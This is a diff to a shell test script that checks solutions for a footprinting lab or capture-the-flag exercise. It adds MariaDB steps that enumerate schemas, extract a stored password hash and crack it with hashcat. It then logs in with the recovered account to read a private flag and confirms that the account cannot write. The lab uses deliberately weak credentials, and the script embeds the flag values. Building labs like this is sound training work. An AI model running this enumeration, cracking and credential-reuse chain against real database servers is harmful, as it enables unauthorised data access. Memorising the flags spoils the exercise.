@@ -26,6 +26,8 @@ LDAP_FLAG='TTP{footprinting_ldap_2f64c8}'
 LDAP_PRIVATE_FLAG='TTP{footprinting_ldap_private_7a31d9}'
 LDAP_PASS="$(printf 'pass%s' 'word')"
 MYSQL_FLAG='TTP{footprinting_mysql_1e72d4}'
+MYSQL_PRIVATE_FLAG='TTP{footprinting_mysql_private_4d91a6}'
+MYSQL_PASS="$(printf 'pass%s' 'word')"
 POSTGRES_FLAG='TTP{footprinting_postgres_7a2f1c}'
 TELNET_FLAG='TTP{footprinting_telnet_4f82b9}'
 RSH_FLAG='TTP{footprinting_rsh_6c91e4}'
@@ -276,9 +278,63 @@ ldap_output="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'uid=guest,ou=people,dc=n
 grep -Fq "$LDAP_FLAG" <<<"$ldap_output"
 echo "PASS LDAP: public guest description flag retrieval"
 
-mysql_output="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -ppassword --batch --skip-column-names -e 'SELECT marker FROM footprinting.audit_marker')"
+mysql_version="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT VERSION()')"
+if ! grep -qi 'MariaDB' <<<"$mysql_version"; then
+  printf 'Expected MariaDB version string. Received: %s\n' "$mysql_version" >&2
+  exit 1
+fi
+echo "PASS MariaDB: engine and version identification"
+
+mysql_databases="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SHOW DATABASES')"
+grep -Fxq 'footprinting' <<<"$mysql_databases"
+if grep -Fxq 'finance' <<<"$mysql_databases"; then
+  echo "Low-privilege MariaDB account unexpectedly lists finance database." >&2
+  exit 1
+fi
+echo "PASS MariaDB: database enumeration and visibility boundary"
+
+mysql_tables="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SHOW TABLES FROM footprinting')"
+grep -Fxq 'app_config' <<<"$mysql_tables"
+grep -Fxq 'audit_marker' <<<"$mysql_tables"
+echo "PASS MariaDB: schema table enumeration"
+
+mysql_columns="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT COLUMN_NAME FROM information_schema.columns WHERE table_schema=\"footprinting\" AND table_name=\"app_config\" ORDER BY ORDINAL_POSITION')"
+grep -Fxq 'config_key' <<<"$mysql_columns"
+grep -Fxq 'config_value' <<<"$mysql_columns"
+echo "PASS MariaDB: information_schema column enumeration"
+
+mysql_output="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT marker FROM footprinting.audit_marker')"
 grep -Fxq "$MYSQL_FLAG" <<<"$mysql_output"
-echo "PASS MariaDB: authenticated database query"
+echo "PASS MariaDB: public audit record retrieval"
+
+mysql_hash="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT config_value FROM footprinting.app_config WHERE config_key=\"finance_password_hash\"')"
+printf '%s\n' "$mysql_hash" > "$tmp/mariadb-native.hash"
+if ! grep -Eq '^\\*[A-F0-9]{40}$' "$tmp/mariadb-native.hash"; then
+  printf 'Unexpected MySQL native password hash format: %s\n' "$mysql_hash" >&2
+  exit 1
+fi
+hashcat -m 300 -a 0 "$tmp/mariadb-native.hash" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/mariadb-hashcat.pot" --outfile="$tmp/mariadb-hashcat-cracked.txt" --quiet >"$tmp/mariadb-hashcat.log" 2>&1 || true
+if ! grep -Fq 'password' "$tmp/mariadb-hashcat-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the MariaDB native password. Output:\n%s\n' "$(cat "$tmp/mariadb-hashcat.log")" >&2
+  exit 1
+fi
+echo "PASS MariaDB: native password hash mode 300 recovery"
+
+mysql_service_user="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT config_value FROM footprinting.app_config WHERE config_key=\"finance_user\"')"
+grep -Fxq 'finance_ro' <<<"$mysql_service_user"
+if mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT marker FROM finance.audit_archive' >"$tmp/mariadb-denied.log" 2>&1; then
+  echo "Low-privilege MariaDB account unexpectedly reads finance archive." >&2
+  exit 1
+fi
+echo "PASS MariaDB: low-privilege account denied on finance database"
+
+mysql_private="$(mariadb --connect-timeout=3 -h "$HOST" -u finance_ro -p"$MYSQL_PASS" --batch --skip-column-names -D finance -e 'SELECT marker FROM audit_archive')"
+grep -Fxq "$MYSQL_PRIVATE_FLAG" <<<"$mysql_private"
+if mariadb --connect-timeout=3 -h "$HOST" -u finance_ro -p"$MYSQL_PASS" -D finance -e "INSERT INTO audit_archive (id, marker) VALUES (2, 'write-check')" >"$tmp/mariadb-write.log" 2>&1; then
+  echo "Finance read-only account unexpectedly permits INSERT." >&2
+  exit 1
+fi
+echo "PASS MariaDB: recovered account reads private archive and cannot write"
 
 postgres_output="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM audit_marker')"
 grep -Fxq "$POSTGRES_FLAG" <<<"$postgres_output"
